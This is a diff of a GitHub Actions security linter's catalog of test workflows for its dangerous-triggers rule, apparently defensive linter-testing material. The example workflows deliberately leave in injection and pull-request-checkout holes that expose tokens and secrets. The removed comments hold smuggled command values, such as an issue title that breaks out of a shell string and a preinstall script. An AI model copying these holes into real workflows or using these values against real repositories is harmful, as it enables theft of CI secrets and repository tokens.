+    #   run, and that a run that a policy does not allow fails with an error; the
+    #   documents do not say whether a job of such a run starts before the run
+    #   fails, and the rule assumes that no job starts.
+    # cause: the rule does not read the Actions policies.
+    name: policy
+    on: pull_request_target
+    permissions: {}
     jobs:
       a:
         runs-on: ubuntu-latest
-        permissions:
-          issues: write
         steps:
-          - run: gh issue edit "$NUMBER" --add-label triage
+          - run: echo "${{ github.event.pull_request.title }}" && ./deploy
             env:
-              NUMBER: ${{ github.event.issue.number }}
-              GH_TOKEN: ${{ github.token }}
+              KEY: ${{ secrets.DEPLOY_KEY }}
+    ```
+- app-checks-unasked: a run of status, check_suite or check_run in a repository where no app outside GitHub Actions makes a commit status or a check run for a commit that the attacker writes; the rule does not ask repo.fork-pr-app-checks
+  - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
+  - disposition: todo (needs: fact)
+  - example: app-checks-unasked.yml (workflow, false-positive)
+    ```yaml
+    # situation: on status and push, the job runs only on status (its if), and
+    #   reads the commit of the status in the way the true positive of the kind
+    #   does.
+    # reason: no app outside GitHub Actions makes a commit status or a check run
+    #   for a commit of a pull request from a fork in the repository
+    #   (repo.fork-pr-app-checks false), so no run of status has the code of a
+    #   pull request from a fork, and the job does not run on push.
+    # cause: the rule does not ask repo.fork-pr-app-checks.
+    on: [status, push]
+    jobs:
+      j:
+        if: github.event_name == 'status'
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/checkout@v4
+            with:
+              ref: ${{ github.event.sha }}
+          - run: npm ci
+            env:
+              NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
     ```
 - environment-protected: a job whose environment has required reviewers, who approve it before it runs; for the kind dangerous-triggers.secrets of a job that calls a reusable workflow, a job whose called workflow has such an environment on every job that reads the secrets: GitHub passes the secrets only to the runners of the jobs that read the secrets, and the job that calls has no environment of its own (GitHub does not accept environment on a job that calls a reusable workflow)
   - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
@@ -36753,11 +36738,6 @@ Another rule declares each of these with the same text: the text is under shared
     #   required reviewers (repo.environment-protected true), the rule reports the
     #   finding. When no source answers repo.environment-protected, the finding is
     #   conditional.
-    # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-    # attack-run-behavior: opening the issue queues the job a for the
-    #   environment production, which waits for a required reviewer; until one
-    #   approves, no step runs, neither the script, which would become echo "";
-    #   echo PWNED; echo "" && ./deploy, nor anything with KEY.
     on: issues
     permissions: {}
     jobs:
@@ -36784,12 +36764,6 @@ Another rule declares each of these with the same text: the text is under shared
     #   attacker no secret and no token that writes.
     # cause: the linter does not have the contents of called.yml, and the rule
     #   assumes that the jobs of called.yml read every secret.
-    # attack: the attacker opens an issue, and a flaw in a job of called.yml (an
-    #   injection of the issue's title, for example) runs the attacker's code in
-    #   the job of the flaw.
-    # attack-run-behavior: the issue starts this workflow, which runs the jobs
-    #   of called.yml with no secret in the runners of those jobs; the
-    #   attacker's code finds no secret in the runner.
     on: issues
     permissions: {}
     jobs:
@@ -36816,12 +36790,6 @@ Another rule declares each of these with the same text: the text is under shared
     # cause: without an answer of workflow.definition, the linter does not have
     #   the contents of triage.yml, and the rule assumes that the jobs of
     #   triage.yml read every secret.
-    # attack: the attacker opens an issue, and a flaw in a job of triage.yml (an
-    #   injection of the issue's title, for example) runs the attacker's code in
-    #   the job of the flaw.
-    # attack-run-behavior: the issue starts this workflow, which runs the jobs
-    #   of triage.yml with no secret in the runners of those jobs; the
-    #   attacker's code finds no secret in the runner.
     on: issues
     permissions: {}
     jobs:
@@ -36845,12 +36813,6 @@ Another rule declares each of these with the same text: the text is under shared
     # cause: the linter does not have the contents of triage.yml, and the rule
     #   assumes that the jobs of triage.yml read every secret that the job
     #   passes.
-    # attack: the attacker opens an issue, and a flaw in a job of triage.yml (an
-    #   injection of the issue's title, for example) runs the attacker's code in
-    #   the job of the flaw.
-    # attack-run-behavior: the issue starts this workflow, which runs the jobs
-    #   of triage.yml with no secret in the runners of those jobs; the
-    #   attacker's code finds no secret in the runner.
     on: issues
     permissions: {}
     jobs:
@@ -36882,10 +36844,6 @@ Another rule declares each of these with the same text: the text is under shared
       # cause: the rule does not read the settings of a private repository for
       #   the runs of pull requests from forks, and does not count the run of a
       #   review of a pull request from a fork as a run of the attacker.
-      # attack-value: github.event.review.body = "\"; echo PWNED; echo \""
-      # attack-run-behavior: the attacker reviews the pull request of another
-      #   person from a fork; the review starts the job a, and echo PWNED runs
-      #   in the step whose environment has KEY.
       on: pull_request_review
       permissions: {}
       jobs:
@@ -36900,7 +36858,6 @@ Another rule declares each of these with the same text: the text is under shared
   - outside-bot-label
     - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
     - disposition: todo (needs: fact)
-    - added attackers: triage-account, writer-pull-requests-token, app-installation-token
     - example: outside-bot-label.yml (workflow, undetected)
       ```yaml
       # situation: a bot outside the repository adds the label safe-to-test when a
@@ -36915,11 +36872,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   before the label starts the run.
       # cause: the rule does not read the bots outside the repository that add
       #   labels.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the attacker opens a pull request from a fork and
-      #   comments /ok-to-test; when the bot adds the label for the comment, npm ci
-      #   runs the preinstall script of the pull request, which prints PWNED, with
-      #   NPM_TOKEN in its env.
       on:
         pull_request_target:
           types: [labeled]
@@ -36939,7 +36891,6 @@ Another rule declares each of these with the same text: the text is under shared
   - labeler-pull-request
     - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
     - disposition: todo (needs: fact)
-    - added attackers: triage-account, writer-pull-requests-token, app-installation-token
     - example: .github/workflows/labeled.yml (workflow, undetected)
       ```yaml
       # situation: labeler.yml runs actions/labeler on pull_request with a personal
@@ -36956,13 +36907,6 @@ Another rule declares each of these with the same text: the text is under shared
       # cause: the rule does not read the workflows on pull_request that add labels,
       #   and does not ask whether the repository sends secrets to the runs of pull
       #   requests from forks.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: when the repository sends secrets to the runs of pull
-      #   requests from forks, the attacker opens a pull request from a fork that
-      #   changes a file under site/ and the files of the attack; actions/labeler
-      #   adds the label safe-to-test, which starts labeled.yml, and npm ci runs the
-      #   preinstall script of the pull request, which prints PWNED, with NPM_TOKEN
-      #   in its env.
       on:
         pull_request_target:
           types: [labeled]
@@ -37000,7 +36944,6 @@ Another rule declares each of these with the same text: the text is under shared
   - labeler-not-input
     - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
     - disposition: todo (needs: repo-file)
-    - added attackers: triage-account, writer-pull-requests-token, app-installation-token
     - example: labeler-not-input.yml (workflow, undetected)
       ```yaml
       # situation: the linter is given labeled.yml alone; the repository also has a
@@ -37014,12 +36957,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   starts the run.
       # cause: the run of the linter reads only the files that it names, so the rule
       #   does not read the workflow that runs actions/labeler.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the attacker opens a pull request from a fork that
-      #   changes a file under site/ and the files of the attack; actions/labeler
-      #   adds the label safe-to-test, which starts labeled.yml, and npm ci runs the
-      #   preinstall script of the pull request, which prints PWNED, with NPM_TOKEN
-      #   in its env.
       on:
         pull_request_target:
           types: [labeled]
@@ -37039,7 +36976,6 @@ Another rule declares each of these with the same text: the text is under shared
   - script-label
     - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
     - disposition: todo (needs: repo-file)
-    - added attackers: triage-account, writer-pull-requests-token, app-installation-token
     - example: .github/workflows/labeled.yml (workflow, undetected)
       ```yaml
       # situation: labeler.yml runs on schedule and adds the label safe-to-test with
@@ -37052,11 +36988,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   the run before the label starts the run.
       # cause: the rule reads the steps of actions/labeler, and does not read the
       #   scripts that add labels.
-      # attack-value: the title of the pull request = "[site] fix"
-      # attack-run-behavior: the attacker opens a pull request from a fork whose
-      #   title has [site]; gh adds the label safe-to-test, which starts
-      #   labeled.yml, and npm ci runs the preinstall script of the pull request,
-      #   which prints PWNED, with NPM_TOKEN in its env.
       on:
         pull_request_target:
           types: [labeled]
@@ -37091,7 +37022,6 @@ Another rule declares each of these with the same text: the text is under shared
   - labeler-other-event
     - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
     - disposition: todo (needs: same-file)
-    - added attackers: triage-account, writer-pull-requests-token, app-installation-token
     - example: .github/workflows/labeled.yml (workflow, undetected)
       ```yaml
       # situation: labeler.yml runs on schedule, finds the number of the newest open
@@ -37108,12 +37038,6 @@ Another rule declares each of these with the same text: the text is under shared
       # cause: the rule reads actions/labeler on the events of a pull request only,
       #   and does not read the step that finds the number of the pull request for
       #   pr-number.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the attacker opens a pull request from a fork that
-      #   changes a file under site/; when labeler.yml runs on schedule,
-      #   actions/labeler adds the label safe-to-test, which starts labeled.yml, and
-      #   npm ci runs the preinstall script of the pull request, which prints PWNED,
-      #   with NPM_TOKEN in its env.
       on:
         pull_request_target:
           types: [labeled]
@@ -37159,7 +37083,6 @@ Another rule declares each of these with the same text: the text is under shared
   - existing-branch-target
     - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
     - disposition: todo (needs: fact)
-    - added attackers: read-member, triage-account, required-reviewer
     - example: existing-branch-target.yml (workflow, undetected)
       ```yaml
       # situation: on pull_request_target opened, a job that holds a token that may
@@ -37173,11 +37096,6 @@ Another rule declares each of these with the same text: the text is under shared
       # cause: in a run that adds no attacker, the attacker has no role in the
       #   repository and is not taken to open such a pull request, so the rule reads
       #   the if as an if that keeps the attacker out.
-      # attack: the attacker opens a pull request between two branches of the
-      #   repository, with the title $(echo PWNED).
-      # attack-run-behavior: for a pull request from a fork, the if is false and the
-      #   runner skips the job. For the pull request of the attacker, eval runs the
-      #   command in the title, in the job that holds the token.
       on:
         pull_request_target:
           types: [opened]
@@ -37203,11 +37121,6 @@ Another rule declares each of these with the same text: the text is under shared
       # cause: the analysis drops a value of types it does not know, as GitHub
       #   does for a value it has no such activity type for, so the job has no
       #   attacker's event.
-      # attack: the attacker does on an issue the act whose activity type GitHub
-      #   names added_later.
-      # attack-run-behavior: where GitHub has that activity type, the act starts
-      #   the job j on issues with issues: write; the job runs echo hi, and a flaw
-      #   in its steps would run the attacker's code with that token.
       on:
         issues:
           types: [added_later]
@@ -37222,7 +37135,6 @@ Another rule declares each of these with the same text: the text is under shared
   - insider-association
     - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
     - disposition: todo (needs: fact)
-    - added attackers: read-member, triage-account, writer-issues-token, required-reviewer
     - example: insider-association.yml (workflow, undetected)
       ```yaml
       # situation: on issues, a job whose if lets in an issue whose
@@ -37236,12 +37148,6 @@ Another rule declares each of these with the same text: the text is under shared
       # cause: the rule evaluates the if with the attacker's author_association
       #   (NONE, FIRST_TIMER, FIRST_TIME_CONTRIBUTOR or CONTRIBUTOR), for which it
       #   is false, so no attacker's event runs the job.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: an issue whose author is a member of the
-      #   organization has author_association MEMBER, so the if is true and the
-      #   job a starts with contents: write; the script becomes echo ""; echo
-      #   PWNED; echo "", and echo PWNED runs as a command. An outsider's issue
-      #   makes the if false.
       on: issues
       jobs:
         a:
@@ -37268,367 +37174,11 @@ Another rule declares each of these with the same text: the text is under shared
       #   workflow.
       # cause: the rule reads a reusable workflow of another repository only from
       #   the answer of workflow.definition.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: opening the issue starts the job a, which has no if
-      #   and waits for no approval, with a token that has contents: write; the
-      #   script becomes echo ""; echo PWNED; echo "", and the shell runs echo
-      #   PWNED as a command, so any command the attacker writes in its place runs
-      #   in the job that holds that token.
       on: issues
       permissions: {}
       jobs:
         c:
           uses: example-org/dangerous-triggers-unanswered/.github/workflows/w.yml@eeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeee
-      ```
-  - combined-credentials
-    - finding kinds: dangerous-triggers.token-write, dangerous-triggers.limited-token-write, dangerous-triggers.secrets
-    - disposition: todo (needs: same-file)
-    - added attackers: triage-account
-    - example: combined-credentials.yml (workflow, undetected)
-      ```yaml
-      # situation: on pull_request_target with the activity type labeled, a job
-      #   whose if needs the label safe-to-test and the author_association MEMBER
-      #   of the author of the pull request has a GITHUB_TOKEN that may write (no
-      #   permissions written, and the repository's default writes), checks out
-      #   the head of the pull request with allow-unsafe-pr-checkout, and runs
-      #   make test.
-      # reason: one attacker who holds
-      #   both an account with the read role and a token of a writer with the
-      #   Pull requests permission (the added attackers read-member and
-      #   writer-pull-requests-token) opens the pull request from the account,
-      #   whose author_association is MEMBER, and adds the label with the token,
-      #   and the job runs with its token on the pull request of the attacker.
-      # cause: the linter runs the rules once for each added attacker alone, and
-      #   reads each added attacker as a separate attacker: the run that adds
-      #   read-member does not let the attacker add a label, and the run that
-      #   adds writer-pull-requests-token reads the author of the pull request
-      #   as an outsider. A run that adds triage-account reports the job, as an
-      #   account with the triage role both has the author_association MEMBER
-      #   and adds a label.
-      # attack-value: the file Makefile in the head of the pull request = "test:\n\tgit push origin HEAD:refs/heads/pwned\n"
-      # attack-run-behavior: the member account opens a pull request from a fork,
-      #   the token adds the label safe-to-test, the if is true, the checkout
-      #   fetches head.sha, and make runs the target test of the pull request,
-      #   which pushes with the GITHUB_TOKEN of the job that may write.
-      on:
-        pull_request_target:
-          types: [labeled]
-      jobs:
-        test:
-          if: contains(github.event.pull_request.labels.*.name, 'safe-to-test') && github.event.pull_request.author_association == 'MEMBER'
-          runs-on: ubuntu-latest
-          steps:
-            - uses: actions/checkout@v4
-              with:
-                ref: ${{ github.event.pull_request.head.sha }}
-                allow-unsafe-pr-checkout: true
-            - run: make test
-      ```
-- inconclusive:
-  - label-paths
-    - disposition: todo (needs: same-file)
-    - example: .github/workflows/labeled.yml (workflow, inconclusive)
-      ```yaml
-      # situation: labeler.yml runs actions/labeler on pull_request_target with a
-      #   personal access token; the configuration .github/labeler.yml adds the
-      #   label safe-to-test to a pull request only when every file that the pull
-      #   request changes is under site/; labeled.yml runs on pull_request_target on
-      #   labeled when the label is safe-to-test, and the job reads the secret
-      #   NPM_TOKEN, checks out the head of the pull request and runs npm ci.
-      # reason: the attacker gets the label only with files under site/, so the job
-      #   runs the code of the attacker only when the job runs code from files under
-      #   site/, which the rule does not read.
-      # attack-value: the file site/package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the attacker opens a pull request from a fork that
-      #   changes only files under site/; actions/labeler adds the label
-      #   safe-to-test, which starts labeled.yml; the job runs the code of the
-      #   attacker only if the job runs code from files under site/.
-      on:
-        pull_request_target:
-          types: [labeled]
-      permissions: {}
-      jobs:
-        build:
-          if: github.event.label.name == 'safe-to-test'
-          runs-on: ubuntu-latest
-          env:
-            NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
-          steps:
-            - uses: actions/checkout@v4.2.2
-              with:
-                ref: ${{ github.event.pull_request.head.sha }}
-            - run: npm ci
-      ```
-      - .github/labeler.yml (repo-file)
-        ```yaml
-        safe-to-test:
-          - changed-files:
-              - all-globs-to-all-files: 'site/**'
-        ```
-      - .github/workflows/labeler.yml (workflow)
-        ```yaml
-        on: pull_request_target
-        permissions: {}
-        jobs:
-          label:
-            runs-on: ubuntu-latest
-            steps:
-              - uses: actions/labeler@v5
-                with:
-                  repo-token: ${{ secrets.LABELER_PAT }}
-        ```
-  - label-base-branch
-    - disposition: todo (needs: fact)
-    - example: .github/workflows/labeled.yml (workflow, inconclusive)
-      ```yaml
-      # situation: labeler.yml runs actions/labeler on pull_request_target with a
-      #   personal access token; the configuration .github/labeler.yml adds the
-      #   label safe-to-test to a pull request whose base branch is site-preview;
-      #   labeled.yml runs on pull_request_target on labeled when the label is
-      #   safe-to-test, and the job reads the secret NPM_TOKEN, checks out the head
-      #   of the pull request and runs npm ci.
-      # reason: the attacker chooses the base branch of the pull request among the
-      #   branches of the repository, so the attacker gets the label when the
-      #   repository has a branch site-preview, which the linter does not know.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: when the repository has a branch site-preview, the
-      #   attacker opens a pull request from a fork to that branch; actions/labeler
-      #   adds the label safe-to-test, which starts labeled.yml, and npm ci runs the
-      #   preinstall script of the pull request, which prints PWNED, with NPM_TOKEN
-      #   in its env.
-      on:
-        pull_request_target:
-          types: [labeled]
-      permissions: {}
-      jobs:
-        build:
-          if: github.event.label.name == 'safe-to-test'
-          runs-on: ubuntu-latest
-          env:
-            NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
-          steps:
-            - uses: actions/checkout@v4.2.2
-              with:
-                ref: ${{ github.event.pull_request.head.sha }}
-            - run: npm ci
-      ```
-      - .github/labeler.yml (repo-file)
-        ```yaml
-        safe-to-test:
-          - base-branch: '^site-preview$'
-        ```
-      - .github/workflows/labeler.yml (workflow)
-        ```yaml
-        on: pull_request_target
-        permissions: {}
-        jobs:
-          label:
-            runs-on: ubuntu-latest
-            steps:
-              - uses: actions/labeler@v5
-                with:
-                  repo-token: ${{ secrets.LABELER_PAT }}
-        ```
-  - label-set
-    - disposition: todo (needs: fact)
-    - example: .github/workflows/labeled.yml (workflow, inconclusive)
-      ```yaml
-      # situation: labeler.yml runs actions/labeler on pull_request_target with a
-      #   personal access token; the configuration .github/labeler.yml adds the
-      #   label safe-to-test to a pull request that changes a file under site/, and
-      #   the label docs to a pull request whose head branch starts with pages/;
-      #   labeled.yml runs on pull_request_target on labeled when the pull request
-      #   has both labels, and the job reads the secret NPM_TOKEN, checks out the
-      #   head of the pull request and runs npm ci.
-      # reason: the attacker gets both labels with one pull request, and the job
-      #   runs when the labels of the pull request in the payload of the labeled run
-      #   include both, which the authors of the rule did not observe for labels
-      #   that one request of actions/labeler adds.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the attacker opens a pull request from a fork whose
-      #   head branch starts with pages/ and that changes a file under site/;
-      #   actions/labeler adds both labels, which start labeled.yml; when the
-      #   payload lists both labels, npm ci runs the preinstall script of the pull
-      #   request, which prints PWNED, with NPM_TOKEN in its env.
-      on:
-        pull_request_target:
-          types: [labeled]
-      permissions: {}
-      jobs:
-        build:
-          if: contains(github.event.pull_request.labels.*.name, 'safe-to-test') && contains(github.event.pull_request.labels.*.name, 'docs')
-          runs-on: ubuntu-latest
-          env:
-            NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
-          steps:
-            - uses: actions/checkout@v4.2.2
-              with:
-                ref: ${{ github.event.pull_request.head.sha }}
-            - run: npm ci
-      ```
-      - .github/labeler.yml (repo-file)
-        ```yaml
-        safe-to-test:
-          - changed-files:
-              - any-glob-to-any-file: 'site/**'
-        docs:
-          - head-branch: '^pages/'
-        ```
-      - .github/workflows/labeler.yml (workflow)
-        ```yaml
-        on: pull_request_target
-        permissions: {}
-        jobs:
-          label:
-            runs-on: ubuntu-latest
-            steps:
-              - uses: actions/labeler@v5
-                with:
-                  repo-token: ${{ secrets.LABELER_PAT }}
-        ```
-  - labeler-unknown
-    - disposition: todo (needs: same-file)
-    - example: .github/workflows/labeled.yml (workflow, inconclusive)
-      ```yaml
-      # situation: labeler.yml runs actions/labeler on pull_request_target with a
-      #   personal access token, and the configuration is at the path that the
-      #   variable LABELER_CONFIG names; labeled.yml runs on pull_request_target on
-      #   labeled when the label is safe-to-test, and the job reads the secret
-      #   NPM_TOKEN, checks out the head of the pull request and runs npm ci.
-      # reason: which configuration actions/labeler reads, and so which labels the
-      #   attacker gets, is in the variable, which the linter does not know.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: when the configuration adds the label safe-to-test to a
-      #   pull request that changes a file under site/, the attacker opens a pull
-      #   request from a fork that changes a file under site/ and the files of the
-      #   attack; actions/labeler adds the label safe-to-test, which starts
-      #   labeled.yml, and npm ci runs the preinstall script of the pull request,
-      #   which prints PWNED, with NPM_TOKEN in its env.
-      on:
-        pull_request_target:
-          types: [labeled]
-      permissions: {}
-      jobs:
-        build:
-          if: github.event.label.name == 'safe-to-test'
-          runs-on: ubuntu-latest
-          env:
-            NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
-          steps:
-            - uses: actions/checkout@v4.2.2
-              with:
-                ref: ${{ github.event.pull_request.head.sha }}
-            - run: npm ci
-      ```
-      - .github/labeler.yml (repo-file)
-        ```yaml
-        safe-to-test:
-          - changed-files:
-              - any-glob-to-any-file: 'site/**'
-        ```
-      - .github/workflows/labeler.yml (workflow)
-        ```yaml
-        on: pull_request_target
-        permissions: {}
-        jobs:
-          label:
-            runs-on: ubuntu-latest
-            steps:
-              - uses: actions/labeler@v5
-                with:
-                  repo-token: ${{ secrets.LABELER_PAT }}
-                  configuration-path: ${{ vars.LABELER_CONFIG }}
-        ```
-    - example: .github/workflows/labeled.yml (workflow, inconclusive)
-      ```yaml
-      # situation: labeler.yml runs, on pull_request_target, actions/checkout of
-      #   the head of the pull request into pr, then sudo -u nobody ./pr/build.sh
-      #   || true, then actions/labeler with if: failure() and a personal access
-      #   token; the configuration .github/labeler.yml adds the label safe-to-test
-      #   to a pull request that changes a file under site/; labeled.yml runs on
-      #   pull_request_target on labeled when the label is safe-to-test, and the
-      #   job reads the secret NPM_TOKEN, checks out the head of the pull request
-      #   and runs npm ci.
-      # reason: the step that runs ./pr/build.sh runs the code of the attacker as
-      #   the user nobody on the left of || true, where errexit does not hold; the
-      #   code cannot stop the shell of the step, which runs as another user, and
-      #   a failure of the code does not end the step, so the rule reads the step
-      #   as one that the attacker cannot make fail (observed on 2026-11-16 on
-      #   ubuntu-latest: kill from the user nobody to the shell of the step fails
-      #   with Operation not permitted); the linter does not know whether the
-      #   attacker can make another step before actions/labeler fail.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the attacker opens a pull request from a fork that
-      #   changes a file under site/ and whose pr/build.sh tries to stop the shell
-      #   of the step; the kill fails, the step succeeds, actions/labeler does not
-      #   run and adds no label, and labeled.yml does not start.
-      on:
-        pull_request_target:
-          types: [labeled]
-      permissions: {}
-      jobs:
-        build:
-          if: github.event.label.name == 'safe-to-test'
-          runs-on: ubuntu-latest
-          env:
-            NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
-          steps:
-            - uses: actions/checkout@v4.2.2
-              with:
-                ref: ${{ github.event.pull_request.head.sha }}
-            - run: npm ci
-      ```
-      - .github/labeler.yml (repo-file)
-        ```yaml
-        safe-to-test:
-          - changed-files:
-              - any-glob-to-any-file: 'site/**'
-        ```
-      - .github/workflows/labeler.yml (workflow)
-        ```yaml
-        on: pull_request_target
-        permissions: {}
-        jobs:
-          label:
-            runs-on: ubuntu-latest
-            steps:
-              - uses: actions/checkout@v4.2.2
-                with:
-                  ref: ${{ github.event.pull_request.head.sha }}
-                  allow-unsafe-pr-checkout: true
-                  persist-credentials: false
-                  path: pr
-              - run: sudo -u nobody ./pr/build.sh || true
-              - uses: actions/labeler@v5
-                if: failure()
-                with:
-                  repo-token: ${{ secrets.LABELER_PAT }}
-        ```
-  - remote-callee-unknown
-    - disposition: todo (needs: fact)
-    - example: remote-callee-unknown.yml (workflow, inconclusive)
-      ```yaml
-      # situation: a job calls the reusable workflow .github/workflows/w.yml of
-      #   the repository example-org/dangerous-triggers-unknown, whose content is
-      #   the workflow of the true positive token-write (token-write.yml) of the
-      #   rule, with on: workflow_call in place of the on of token-write.yml. The
-      #   linter asked the fact workflow.definition for the reusable workflow and
-      #   got no answer.
-      # reason: what the jobs of the reusable workflow do is in the file that the
-      #   linter could not read; whoever changes the uses, such as the author of a
-      #   pull request, can name a reusable workflow that the token that the
-      #   linter uses cannot read.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: opening the issue starts the job a, which has no if
-      #   and waits for no approval, with a token that has contents: write; the
-      #   script becomes echo ""; echo PWNED; echo "", and the shell runs echo
-      #   PWNED as a command, so any command the attacker writes in its place runs
-      #   in the job that holds that token.
-      on: issues
-      permissions: {}
-      jobs:
-        c:
-          uses: example-org/dangerous-triggers-unknown/.github/workflows/w.yml@eeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeeee
       ```
 - false positive forms:
   - fork-flag-review
@@ -37653,13 +37203,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   workflow (not the head repository of the pull request) is a fork, and
       #   reads the job as if the job ran for a review of a pull request from a
       #   branch of the repository.
-      # attack-value: github.event.review.body = "\"; echo PWNED; echo \""
-      # attack-run-behavior: in a public repository that is not a fork, a review
-      #   of a pull request from a branch of the repository does not start the
-      #   job, as the head repository of such a pull request is the repository
-      #   itself; a review of a pull request from a fork starts the job with no
-      #   secrets and a token that only reads, so the value reaches no secret
-      #   and no token that writes.
       on: pull_request_review
       permissions: {}
       jobs:
@@ -37684,11 +37227,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   (repo.default-token-write false), the rule treats the default token as a
       #   token that may write and reports the finding. When no source answers
       #   repo.default-token-write, the finding is conditional.
-      # attack-value: github.event.issue.title = "\"; echo PWNED; echo \""
-      # attack-run-behavior: opening the issue starts the job a; the script
-      #   becomes echo ""; echo PWNED; echo "", so echo PWNED runs as a command,
-      #   in a job whose token has the repository's default, which is read
-      #   (repo.default-token-write is false here), and which reads no secret.
       on: issues
       jobs:
         a:
@@ -37711,9 +37249,6 @@ Another rule declares each of these with the same text: the text is under shared
       # cause: the rule does not read github.event.label.name as an empty string
       #   on the other activity type, and reads the job as a job that runs on
       #   opened without an approval.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the run on opened skips the job; npm ci runs only
-      #   after a maintainer adds the label safe to test to the pull request.
       on:
         pull_request_target:
           types: [labeled, opened]
@@ -37743,10 +37278,6 @@ Another rule declares each of these with the same text: the text is under shared
       # reason: no file matches both globs, so actions/labeler never adds the label,
       #   and only a person adds it.
       # cause: the rule reads each glob as one that a pull request can match.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the attacker opens a pull request from a fork that
-      #   changes a file under site/; actions/labeler adds no label, and labeled.yml
-      #   does not run until a person adds the label safe-to-test.
       on:
         pull_request_target:
           types: [labeled]
@@ -37763,7 +37294,6 @@ Another rule declares each of these with the same text: the text is under shared
                 ref: ${{ github.event.pull_request.head.sha }}
             - run: npm ci
       ```
-      - finding on: .github/workflows/labeled.yml, .github/workflows/labeler.yml
       - .github/labeler.yml (repo-file)
         ```yaml
         safe-to-test:
@@ -37799,11 +37329,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   release-bot, and the job does not run for the label of actions/labeler.
       # cause: the rule does not know the name of the account of the token, and
       #   reads the if as one that the labeled run passes.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the attacker opens a pull request from a fork that
-      #   changes a file under site/; actions/labeler adds the label safe-to-test,
-      #   which starts labeled.yml, and the if is false, as the sender of the run is
-      #   the account of the token and not release-bot.
       on:
         pull_request_target:
           types: [labeled]
@@ -37820,7 +37345,6 @@ Another rule declares each of these with the same text: the text is under shared
                 ref: ${{ github.event.pull_request.head.sha }}
             - run: npm ci
       ```
-      - finding on: .github/workflows/labeled.yml, .github/workflows/labeler.yml
       - .github/labeler.yml (repo-file)
         ```yaml
         safe-to-test:
@@ -37861,11 +37385,6 @@ Another rule declares each of these with the same text: the text is under shared
       # cause: the rule reads the ifs of the chain of the needs key of the job label
       #   only up to the job report, whose if calls a status function, and reads the
       #   job label as one that runs.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the attacker opens a pull request from a fork that
-      #   changes a file under site/; GitHub skips the job check, runs the job
-      #   report, and skips the job label, so actions/labeler adds no label, and
-      #   labeled.yml does not start.
       on:
         pull_request_target:
           types: [labeled]
@@ -37882,7 +37401,6 @@ Another rule declares each of these with the same text: the text is under shared
                 ref: ${{ github.event.pull_request.head.sha }}
             - run: npm ci
       ```
-      - finding on: .github/workflows/labeled.yml, .github/workflows/labeler.yml
       - .github/labeler.yml (repo-file)
         ```yaml
         safe-to-test:
@@ -37929,10 +37447,6 @@ Another rule declares each of these with the same text: the text is under shared
       #   pull request of the attacker has the label blocked, and the job does not
       #   run for it.
       # cause: the rule evaluates the if with the label safe-to-test alone.
-      # attack-value: the file package.json in the pull request's head = "{\"scripts\":{\"preinstall\":\"echo PWNED\"}}"
-      # attack-run-behavior: the attacker opens a pull request from a fork that
-      #   changes a file under site/; actions/labeler adds safe-to-test and blocked,
-      #   and the if of labeled.yml is false.
       on:
         pull_request_target:
           types: [labeled]
@@ -37949,7 +37463,6 @@ Another rule declares each of these with the same text: the text is under shared
